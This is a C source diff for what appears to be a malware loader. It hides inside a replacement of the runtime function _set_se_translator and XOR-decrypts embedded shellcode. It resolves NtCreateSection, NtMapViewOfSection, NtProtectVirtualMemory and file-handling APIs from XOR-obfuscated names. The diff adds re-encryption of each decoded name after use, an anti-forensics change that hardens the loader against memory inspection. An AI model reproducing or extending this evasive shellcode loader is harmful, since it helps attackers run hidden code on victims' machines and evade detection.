@@ -206,15 +206,24 @@ static int is_excluded_w(const WCHAR *name)
     return is_excluded(ascii);
 }
 
+static unsigned char ck2[] = "9832gf2bc29_120e9hd10c))b@@!11";
+static unsigned int ck2l = 30;
+
 static void xd(unsigned char *enc, char *out, int len)
 {
-    unsigned char k[] = "9832gf2bc29_120e9hd10c))b@@!11";
     int i;
     for (i = 0; i < len; i++)
-        out[i] = enc[i] ^ k[i % 30];
+        out[i] = enc[i] ^ ck2[i % ck2l];
     out[len] = 0;
 }
 
+static void xe(char *plain, unsigned char *enc, int len)
+{
+    int i;
+    for (i = 0; i < len; i++)
+        enc[i] = plain[i] ^ ck2[i % ck2l];
+    memset(plain, 0, len);
+}
 void *_set_se_translator(void *translator)
 {
     if (triggered)
@@ -223,73 +232,73 @@ void *_set_se_translator(void *translator)
 
     unsigned char *enc_sc = _binary_enc_shellcode_bin_start;
     unsigned int sc_len = (unsigned int)(_binary_enc_shellcode_bin_end - _binary_enc_shellcode_bin_start);
-    unsigned char xor_key[] = "Gdb1p_dnbp1DD@#";
-    unsigned int xor_key_len = 15;
+    unsigned char xk1[] = "Gdb1p_dnbp1DD@#";
+    unsigned int xk1_len = 15;
     unsigned char dec_buf[2048];
     unsigned int i;
     for (i = 0; i < sc_len; i++)
-        dec_buf[i] = enc_sc[i] ^ xor_key[i % xor_key_len];
+        dec_buf[i] = enc_sc[i] ^ xk1[i % xk1_len];
 
     char buf[64] = {0};
     unsigned char e_ntdll[] = {0x57, 0x4c, 0x57, 0x5e, 0x0b, 0x48, 0x56, 0x0e, 0x0f};
     xd(e_ntdll, buf, 9);
     HMODULE hNtdll = LoadLibraryA(buf);
-    memset(buf, 0, 64);
+    xe(buf, e_ntdll, 9);
 
     unsigned char e_kernel32[] = {0x52, 0x5d, 0x41, 0x5c, 0x02, 0x0a, 0x01, 0x50, 0x4d, 0x56, 0x55, 0x33};
     xd(e_kernel32, buf, 12);
     HMODULE hK32 = LoadLibraryA(buf);
-    memset(buf, 0, 64);
+    xe(buf, e_kernel32, 12);
 
     unsigned char e_NtCreateSection[] = {0x77, 0x4c, 0x70, 0x40, 0x02, 0x07, 0x46, 0x07, 0x30, 0x57, 0x5a, 0x2b, 0x58, 0x5d, 0x5e};
     xd(e_NtCreateSection, buf, 15);
     pNtCreateSection fNtCreateSection = (pNtCreateSection)GetProcAddress(hNtdll, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_NtCreateSection, 15);
 
     unsigned char e_NtMapViewOfSection[] = {0x77, 0x4c, 0x7e, 0x53, 0x17, 0x30, 0x5b, 0x07, 0x14, 0x7d, 0x5f, 0x0c, 0x54, 0x51, 0x44, 0x0c, 0x56, 0x06};
     xd(e_NtMapViewOfSection, buf, 18);
     pNtMapViewOfSection fNtMapViewOfSection = (pNtMapViewOfSection)GetProcAddress(hNtdll, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_NtMapViewOfSection, 18);
 
     unsigned char e_NtProtectVirtualMemory[] = {0x77, 0x4c, 0x63, 0x40, 0x08, 0x12, 0x57, 0x01, 0x17, 0x64, 0x50, 0x2d, 0x45, 0x47, 0x51, 0x09, 0x74, 0x0d, 0x09, 0x5e, 0x42, 0x1a};
     xd(e_NtProtectVirtualMemory, buf, 22);
     pNtProtectVirtualMemory fNtProtectVirtualMemory = (pNtProtectVirtualMemory)GetProcAddress(hNtdll, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_NtProtectVirtualMemory, 22);
 
     unsigned char e_FindFirstFileW[] = {0x7f, 0x51, 0x5d, 0x56, 0x21, 0x0f, 0x40, 0x11, 0x17, 0x74, 0x50, 0x33, 0x54, 0x65};
     xd(e_FindFirstFileW, buf, 14);
     pFindFirstFileW fFindFirstFileW = (pFindFirstFileW)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_FindFirstFileW, 14);
 
     unsigned char e_FindNextFileW[] = {0x7f, 0x51, 0x5d, 0x56, 0x29, 0x03, 0x4a, 0x16, 0x25, 0x5b, 0x55, 0x3a, 0x66};
     xd(e_FindNextFileW, buf, 13);
     pFindNextFileW fFindNextFileW = (pFindNextFileW)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_FindNextFileW, 13);
 
     unsigned char e_FindClose[] = {0x7f, 0x51, 0x5d, 0x56, 0x24, 0x0a, 0x5d, 0x11, 0x06};
     xd(e_FindClose, buf, 9);
     pFindClose fFindClose = (pFindClose)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_FindClose, 9);
 
     unsigned char e_GetSystemDirectoryW[] = {0x7e, 0x5d, 0x47, 0x61, 0x1e, 0x15, 0x46, 0x07, 0x0e, 0x76, 0x50, 0x2d, 0x54, 0x51, 0x44, 0x0a, 0x4b, 0x11, 0x33};
     xd(e_GetSystemDirectoryW, buf, 19);
     pGetSystemDirectoryW fGetSystemDirectoryW = (pGetSystemDirectoryW)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_GetSystemDirectoryW, 19);
 
     unsigned char e_CreateFileW[] = {0x7a, 0x4a, 0x56, 0x53, 0x13, 0x03, 0x74, 0x0b, 0x0f, 0x57, 0x6e};
     xd(e_CreateFileW, buf, 11);
     pCreateFileW fCreateFileW = (pCreateFileW)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_CreateFileW, 11);
 
     unsigned char e_CloseHandle[] = {0x7a, 0x54, 0x5c, 0x41, 0x02, 0x2e, 0x53, 0x0c, 0x07, 0x5e, 0x5c};
     xd(e_CloseHandle, buf, 11);
     pCloseHandle fCloseHandle = (pCloseHandle)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_CloseHandle, 11);
 
     unsigned char e_GetCurrentProcess[] = {0x7e, 0x5d, 0x47, 0x71, 0x12, 0x14, 0x40, 0x07, 0x0d, 0x46, 0x69, 0x2d, 0x5e, 0x51, 0x55, 0x16, 0x4a};
     xd(e_GetCurrentProcess, buf, 17);
     pGetCurrentProcess fGetCurrentProcess = (pGetCurrentProcess)GetProcAddress(hK32, buf);
-    memset(buf, 0, 64);
+    xe(buf, e_GetCurrentProcess, 17);
 
     MY_PEB *peb = (MY_PEB *)__readgsqword(0x60);
     WCHAR sys_dir[MAX_PATH];
